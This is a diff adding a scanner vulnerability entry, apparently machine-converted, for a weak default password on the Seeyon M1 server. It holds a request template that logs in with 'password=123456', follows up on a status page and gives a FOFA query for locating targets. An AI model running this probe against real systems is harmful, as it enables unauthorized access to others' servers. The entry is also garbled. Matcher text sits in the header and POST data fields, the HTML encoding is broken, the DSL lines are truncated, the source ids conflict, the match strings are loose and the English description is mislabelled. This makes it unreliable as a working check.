@@ -1,0 +1,141 @@
+Id:
+VulnIde: 'vuln-Tss-4998'
+Name: '致远-M1-index-弱口令'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/management/status.jsp'
+    Headers: |-
+      cookie-reuse: true
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - "status_code_2==200 && contains_all(body_2,'JVM Version')"
+      %3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】致远-M1-index-弱口令
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: seeyon-m1-weakpassword
+  info:
+   name: 致远-m1-index-弱口令
+   author: rain
+   severity: high
+   metadata:
+   fofa-query: body="M1-Server 已启动" 
+  requests:
+   - raw:
+   - |
+   POST /management/index.jsp HTTP/1.1
+   Host: {{Hostname}}
+   Content-Length: 15
+   Cache-Control: max-age=0
+   Upgrade-Insecure-Requests: 1
+   Content-Type: application/x-www-form-urlencoded
+   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.97 Safari/537.36
+   Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+   Accept-Encoding: gzip, deflate
+   Accept-Language: zh-CN,zh;q=0.9
+   Connection: close
+   password=123456
+   - |
+   GET /management/status.jsp HTTP/1.1
+   Host: {{Hostname}}
+   Content-Length: 15
+   Cache-Control: max-age=0
+   Upgrade-Insecure-Requests: 1
+   cookie-reuse: true
+   matchers:
+   - type: dsl
+   dsl:
+   - "status_code_2==200 && contains_all(body_2,'JVM
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-6490）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106490
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远-M1-index-弱口令
+    Description: |
+      【语料描述】致远-M1-index-弱口令
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: seeyon-m1-weakpassword
+      info:
+       name: 致远-m1-index-弱口令
+       author: rain
+       severity: high
+       metadata:
+       fofa-query: body="M1-Server 已启动" 
+      requests:
+       - raw:
+       - |
+       POST /management/index.jsp HTTP/1.1
+       Host: {{Hostname}}
+       Content-Length: 15
+       Cache-Control: max-age=0
+       Upgrade-Insecure-Requests: 1
+       Content-Type: application/x-www-form-urlencoded
+       User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.5845.97 Safari/537.36
+       Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+       Accept-Encoding: gzip, deflate
+       Accept-Language: zh-CN,zh;q=0.9
+       Connection: close
+       password=123456
+       - |
+       GET /management/status.jsp HTTP/1.1
+       Host: {{Hostname}}
+       Content-Length: 15
+       Cache-Control: max-age=0
+       Upgrade-Insecure-Requests: 1
+       cookie-reuse: true
+       matchers:
+       - type: dsl
+       dsl:
+       - "status_code_2==200 && contains_all(body_2,'JVM
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-6490）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-6490)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-6490). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
